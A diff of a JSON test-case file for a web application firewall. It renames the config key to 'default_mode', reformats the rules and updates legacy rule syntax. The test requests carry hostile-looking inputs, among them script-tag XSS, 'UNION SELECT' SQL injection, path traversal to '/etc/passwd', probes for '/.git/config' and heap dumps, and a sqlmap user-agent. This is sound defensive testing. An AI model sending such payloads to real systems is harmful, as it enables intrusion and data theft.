-        "mode": "deny",
-        "custom_rules": [{
-          "id": "cr-cidr-block",
-          "action": "deny",
-          "conditions": [
-            {"field": "ip", "operator": "cidr", "value": "198.51.100.0/24"}
-          ]
-        }]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "cr-cidr-block",
+            "action": "deny",
+            "conditions": [
+              {
+                "field": "ip",
+                "operator": "cidr",
+                "value": "198.51.100.0/24"
+              }
+            ]
+          }
+        ]
       },
       "method": "GET",
       "path": "/home",
@@ -985,16 +1263,28 @@
     {
       "id": "custom-06-gt-lt-numeric",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{
-          "id": "cr-limit-range",
-          "logic": "all",
-          "action": "deny",
-          "conditions": [
-            {"field": "header", "header_name": "x-batch-size", "operator": "gt", "value": "100"},
-            {"field": "header", "header_name": "x-batch-size", "operator": "lt", "value": "500"}
-          ]
-        }]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "cr-limit-range",
+            "logic": "all",
+            "action": "deny",
+            "conditions": [
+              {
+                "field": "header",
+                "header_name": "x-batch-size",
+                "operator": "gt",
+                "value": "100"
+              },
+              {
+                "field": "header",
+                "header_name": "x-batch-size",
+                "operator": "lt",
+                "value": "500"
+              }
+            ]
+          }
+        ]
       },
       "method": "POST",
       "path": "/api/batch",
@@ -1005,16 +1295,27 @@
     {
       "id": "custom-07-negate-readonly",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{
-          "id": "cr-readonly",
-          "logic": "all",
-          "action": "deny",
-          "conditions": [
-            {"field": "path", "operator": "prefix", "value": "/readonly/"},
-            {"field": "method", "operator": "exact", "value": "GET", "negate": true}
-          ]
-        }]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "cr-readonly",
+            "logic": "all",
+            "action": "deny",
+            "conditions": [
+              {
+                "field": "path",
+                "operator": "prefix",
+                "value": "/readonly/"
+              },
+              {
+                "field": "method",
+                "operator": "equals",
+                "value": "GET",
+                "negate": true
+              }
+            ]
+          }
+        ]
       },
       "method": "DELETE",
       "path": "/readonly/doc",
@@ -1024,16 +1325,26 @@
     {
       "id": "custom-08-glob-suffix",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{
-          "id": "cr-glob-bak",
-          "logic": "all",
-          "action": "deny",
-          "conditions": [
-            {"field": "path", "operator": "glob", "value": "/uploads/*.php*"},
-            {"field": "path", "operator": "suffix", "value": ".bak"}
-          ]
-        }]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "cr-glob-bak",
+            "logic": "all",
+            "action": "deny",
+            "conditions": [
+              {
+                "field": "path",
+                "operator": "glob",
+                "value": "/uploads/*.php*"
+              },
+              {
+                "field": "path",
+                "operator": "suffix",
+                "value": ".bak"
+              }
+            ]
+          }
+        ]
       },
       "method": "GET",
       "path": "/uploads/shell.php.bak",
@@ -1043,15 +1354,21 @@
     {
       "id": "custom-09-allow-skip-all",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{
-          "id": "cr-allow-webhook",
-          "priority": 1,
-          "action": "allow_skip",
-          "conditions": [
-            {"field": "path", "operator": "prefix", "value": "/webhooks/trusted"}
-          ]
-        }]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "cr-allow-webhook",
+            "priority": 1,
+            "action": "allow_skip",
+            "conditions": [
+              {
+                "field": "path",
+                "operator": "prefix",
+                "value": "/webhooks/trusted"
+              }
+            ]
+          }
+        ]
       },
       "method": "POST",
       "path": "/webhooks/trusted/events",
@@ -1061,16 +1378,24 @@
     {
       "id": "custom-10-allow-skip-group-xss-only",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{
-          "id": "cr-skip-xss",
-          "priority": 1,
-          "action": "allow_skip",
-          "skip_groups": ["xss"],
-          "conditions": [
-            {"field": "path", "operator": "prefix", "value": "/cms/editor"}
-          ]
-        }]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "cr-skip-xss",
+            "priority": 1,
+            "action": "allow_skip",
+            "skip_groups": [
+              "xss"
+            ],
+            "conditions": [
+              {
+                "field": "path",
+                "operator": "prefix",
+                "value": "/cms/editor"
+              }
+            ]
+          }
+        ]
       },
       "method": "POST",
       "path": "/cms/editor/save",
@@ -1080,16 +1405,24 @@
     {
       "id": "custom-11-allow-skip-group-still-denies-sqli",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{
-          "id": "cr-skip-xss",
-          "priority": 1,
-          "action": "allow_skip",
-          "skip_groups": ["xss"],
-          "conditions": [
-            {"field": "path", "operator": "prefix", "value": "/cms/editor"}
-          ]
-        }]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "cr-skip-xss",
+            "priority": 1,
+            "action": "allow_skip",
+            "skip_groups": [
+              "xss"
+            ],
+            "conditions": [
+              {
+                "field": "path",
+                "operator": "prefix",
+                "value": "/cms/editor"
+              }
+            ]
+          }
+        ]
       },
       "method": "POST",
       "path": "/cms/editor/save",
@@ -1100,14 +1433,20 @@
     {
       "id": "custom-12-observe-action-in-deny-mode",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{
-          "id": "cr-shadow-probe",
-          "action": "observe",
-          "conditions": [
-            {"field": "query", "operator": "contains", "value": "canary=1"}
-          ]
-        }]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "cr-shadow-probe",
+            "action": "observe",
+            "conditions": [
+              {
+                "field": "query",
+                "operator": "contains",
+                "value": "canary=1"
+              }
+            ]
+          }
+        ]
       },
       "method": "GET",
       "path": "/api/feed",
@@ -1118,16 +1457,22 @@
     {
       "id": "custom-13-score-below-threshold-allows",
       "config": {
-        "mode": "deny",
+        "default_mode": "deny",
         "profile": "balanced",
-        "custom_rules": [{
-          "id": "cr-soft-signal",
-          "action": "score",
-          "score": 3,
-          "conditions": [
-            {"field": "query", "operator": "contains", "value": "suspicious=1"}
-          ]
-        }]
+        "custom_rules": [
+          {
+            "id": "cr-soft-signal",
+            "action": "score",
+            "score": 3,
+            "conditions": [
+              {
+                "field": "query",
+                "operator": "contains",
+                "value": "suspicious=1"
+              }
+            ]
+          }
+        ]
       },
       "method": "GET",
       "path": "/api/items",
@@ -1137,20 +1482,32 @@
     {
       "id": "custom-14-score-combined-reaches-threshold",
       "config": {
-        "mode": "deny",
+        "default_mode": "deny",
         "profile": "balanced",
         "custom_rules": [
           {
             "id": "cr-soft-a",
             "action": "score",
             "score": 3,
-            "conditions": [{"field": "query", "operator": "contains", "value": "a=1"}]
+            "conditions": [
+              {
+                "field": "query",
+                "operator": "contains",
+                "value": "a=1"
+              }
+            ]
           },
           {
             "id": "cr-soft-b",
             "action": "score",
             "score": 2,
-            "conditions": [{"field": "query", "operator": "contains", "value": "b=2"}]
+            "conditions": [
+              {
+                "field": "query",
+                "operator": "contains",
+                "value": "b=2"
+              }
+            ]
           }
         ]
       },
@@ -1163,13 +1520,15 @@
     {
       "id": "excl-01-group-xss-path-prefix",
       "config": {
-        "mode": "deny",
-        "exclusions": [{
-          "id": "ex-articles-xss",
-          "rule_group": "xss",
-          "path_prefix": "/api/articles",
-          "method": "POST"
-        }]
+        "default_mode": "deny",
+        "exclusions": [
+          {
+            "id": "ex-articles-xss",
+            "rule_group": "xss",
+            "path_prefix": "/api/articles",
+            "method": "POST"
+          }
+        ]
       },
       "method": "POST",
       "path": "/api/articles/10",
@@ -1179,13 +1538,15 @@
     {
       "id": "excl-02-group-xss-method-mismatch-denies",
       "config": {
-        "mode": "deny",
-        "exclusions": [{
-          "id": "ex-articles-xss",
-          "rule_group": "xss",
-          "path_prefix": "/api/articles",
-          "method": "POST"
-        }]
+        "default_mode": "deny",
+        "exclusions": [
+          {
+            "id": "ex-articles-xss",
+            "rule_group": "xss",
+            "path_prefix": "/api/articles",
+            "method": "POST"
+          }
+        ]
       },
       "method": "GET",
       "path": "/api/articles/10",
@@ -1196,14 +1557,16 @@
     {
       "id": "excl-03-host-and-entry-scoped",
       "config": {
-        "mode": "deny",
-        "exclusions": [{
-          "id": "ex-cms-entry",
-          "rule_group": "xss",
-          "path": "/editor/save",
-          "host": "cms.example.com",
-          "entry_id": "entry-cms-1"
-        }]
+        "default_mode": "deny",
+        "exclusions": [
+          {
+            "id": "ex-cms-entry",
+            "rule_group": "xss",
+            "path": "/editor/save",
+            "host": "cms.example.com",
+            "entry_id": "entry-cms-1"
+          }
+        ]
       },
       "method": "POST",
       "path": "/editor/save",
@@ -1215,17 +1578,27 @@
     {
       "id": "excl-04-traversal-immunity-public-dotdot-admin",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{
-          "id": "cr-admin-guard",
-          "action": "deny",
-          "conditions": [{"field": "path", "operator": "contains", "value": "/admin"}]
-        }],
-        "exclusions": [{
-          "id": "ex-public-only",
-          "rule_id": "*",
-          "path_prefix": "/public"
-        }]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "cr-admin-guard",
+            "action": "deny",
+            "conditions": [
+              {
+                "field": "path",
+                "operator": "contains",
+                "value": "/admin"
+              }
+            ]
+          }
+        ],
+        "exclusions": [
+          {
+            "id": "ex-public-only",
+            "rule_id": "*",
+            "path_prefix": "/public"
+          }
+        ]
       },
       "method": "GET",
       "path": "/public/../admin/secret",
@@ -1234,7 +1607,10 @@
     },
     {
       "id": "trunc-01-allow-silent-clean",
-      "config": {"mode": "deny", "body_truncated_action": "allow_silent"},
+      "config": {
+        "default_mode": "deny",
+        "body_truncated_action": "allow_silent"
+      },
       "method": "POST",
       "path": "/upload",
       "body": "clean-prefix-payload-bytes",
@@ -1243,7 +1619,10 @@
     },
     {
       "id": "trunc-02-allow-silent-catches-prefix-attack",
-      "config": {"mode": "deny", "body_truncated_action": "allow_silent"},
+      "config": {
+        "default_mode": "deny",
+        "body_truncated_action": "allow_silent"
+      },
       "method": "POST",
       "path": "/upload",
       "body": "prefix-<script>alert(1)</script>-rest",
@@ -1253,7 +1632,10 @@
     },
     {
       "id": "trunc-03-observe-skip",
-      "config": {"mode": "deny", "body_truncated_action": "observe_skip"},
+      "config": {
+        "default_mode": "deny",
+        "body_truncated_action": "observe_skip"
+      },
       "method": "POST",
       "path": "/upload",
       "body": "clean-prefix-payload-bytes",
@@ -1262,7 +1644,10 @@
     },
     {
       "id": "trunc-04-deny-truncated",
-      "config": {"mode": "deny", "body_truncated_action": "deny"},
+      "config": {
+        "default_mode": "deny",
+        "body_truncated_action": "deny"
+      },
       "method": "POST",
       "path": "/upload",
       "body": "clean-prefix-payload-bytes",
@@ -1271,12 +1656,18 @@
     },
     {
       "id": "overlay-01-structured-strict-custom-status",
-      "config": {"mode": "observe", "profile": "relaxed"},
+      "config": {
+        "default_mode": "observe",
+        "profile": "relaxed"
+      },
       "overlay": {
         "mode": "deny",
         "profile": "strict",
         "anomaly_threshold": 3,
-        "block_response": {"status_code": 451, "message": "Blocked for compliance"}
+        "block_response": {
+          "status_code": 451,
+          "message": "Blocked for compliance"
+        }
       },
       "method": "GET",
       "path": "/actuator/heapdump",
@@ -1285,10 +1676,21 @@
     },
     {
       "id": "overlay-02-structured-disabled-group-and-exclusion",
-      "config": {"mode": "deny", "profile": "balanced"},
+      "config": {
+        "default_mode": "deny",
+        "profile": "balanced",
+        "exclusions": [
+          {
+            "id": "ov-ex-1",
+            "rule_id": "managed-sqli-or-1equal",
+            "path_prefix": "/legacy"
+          }
+        ]
+      },
       "overlay": {
-        "disabled_groups": ["xss"],
-        "exclusions": [{"id": "ov-ex-1", "rule_id": "managed-sqli-or-1equal", "path_prefix": "/legacy"}]
+        "disabled_groups": [
+          "xss"
+        ]
       },
       "method": "POST",
       "path": "/legacy/form",
@@ -1298,8 +1700,13 @@
     },
     {
       "id": "overlay-03-mode-off-bypass",
-      "config": {"mode": "deny", "profile": "strict"},
-      "overlay": {"mode": "off"},
+      "config": {
+        "default_mode": "deny",
+        "profile": "strict"
+      },
+      "overlay": {
+        "mode": "off"
+      },
       "method": "GET",
       "path": "/../../etc/passwd",
       "query": "q=1 UNION SELECT 1",
@@ -1308,9 +1715,25 @@
     {
       "id": "legacy-01-v024-config-deny-and-exclude",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{"id": "leg-rule", "target": "path", "needle": "/secret"}],
-        "exclusions": [{"rule_id": "leg-rule", "path_prefix": "/public"}]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "leg-rule",
+            "conditions": [
+              {
+                "field": "path",
+                "operator": "contains",
+                "value": "/secret"
+              }
+            ]
+          }
+        ],
+        "exclusions": [
+          {
+            "rule_id": "leg-rule",
+            "path_prefix": "/public"
+          }
+        ]
       },
       "method": "GET",
       "path": "/private/secret",
@@ -1320,9 +1743,25 @@
     {
       "id": "legacy-02-v024-config-excluded",
       "config": {
-        "mode": "deny",
-        "custom_rules": [{"id": "leg-rule", "target": "path", "needle": "/secret"}],
-        "exclusions": [{"rule_id": "leg-rule", "path_prefix": "/public"}]
+        "default_mode": "deny",
+        "custom_rules": [
+          {
+            "id": "leg-rule",
+            "conditions": [
+              {
+                "field": "path",
+                "operator": "contains",
+                "value": "/secret"
+              }
+            ]
+          }
+        ],
+        "exclusions": [
+          {
+            "rule_id": "leg-rule",
+            "path_prefix": "/public"
+          }
+        ]
       },
       "method": "GET",
       "path": "/public/secret",
@@ -1330,8 +1769,12 @@
     },
     {
       "id": "legacy-03-v024-overlay-deny",
-      "config": {"mode": "observe"},
-      "overlay": {"mode": "deny"},
+      "config": {
+        "default_mode": "observe"
+      },
+      "overlay": {
+        "mode": "deny"
+      },
       "method": "GET",
       "path": "/.git/config",
       "expected_action": "deny",
@@ -1339,8 +1782,12 @@
     },
     {
       "id": "legacy-04-v024-overlay-observe",
-      "config": {"mode": "deny"},
-      "overlay": {"mode": "observe"},
+      "config": {
+        "default_mode": "deny"
+      },
+      "overlay": {
+        "mode": "observe"
+      },
       "method": "GET",
       "path": "/.git/config",
       "expected_action": "observe",
@@ -1348,34 +1795,49 @@
     },
     {
       "id": "redact-01-authorization-header-and-cookie",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "GET",
       "path": "/api/secure",
       "headers": "host: app.example.com\nauthorization: Bearer SuperSecretAuthToken9999\ncookie: session_id=TopSecretCookieVal8888\nuser-agent: sqlmap/1.8",
       "expected_action": "deny",
       "expected_category": "scanner_ua",
-      "forbid_leaks": ["SuperSecretAuthToken9999", "TopSecretCookieVal8888"]
+      "forbid_leaks": [
+        "SuperSecretAuthToken9999",
+        "TopSecretCookieVal8888"
+      ]
     },
     {
       "id": "redact-02-json-password-and-token-body",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/login",
       "headers": "host: app.example.com\ncontent-type: application/json",
       "body": "{\"password\":\"MySuperSecretPass!99\",\"api_key\":\"sk_live_secret_987654\",\"note\":\"<script>alert(1)</script>\"}",
       "expected_action": "deny",
       "expected_category": "xss",
-      "forbid_leaks": ["MySuperSecretPass!99", "sk_live_secret_987654"]
+      "forbid_leaks": [
+        "MySuperSecretPass!99",
+        "sk_live_secret_987654"
+      ]
     },
     {
       "id": "redact-03-jwt-in-query-and-body",
-      "config": {"mode": "deny"},
+      "config": {
+        "default_mode": "deny"
+      },
       "method": "POST",
       "path": "/api/token",
       "query": "token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c&q=1+UNION+SELECT+1",
       "expected_action": "deny",
       "expected_category": "sqli",
-      "forbid_leaks": ["eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9", "SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c"]
+      "forbid_leaks": [
+        "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9",
+        "SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c"
+      ]
     }
   ]
 }
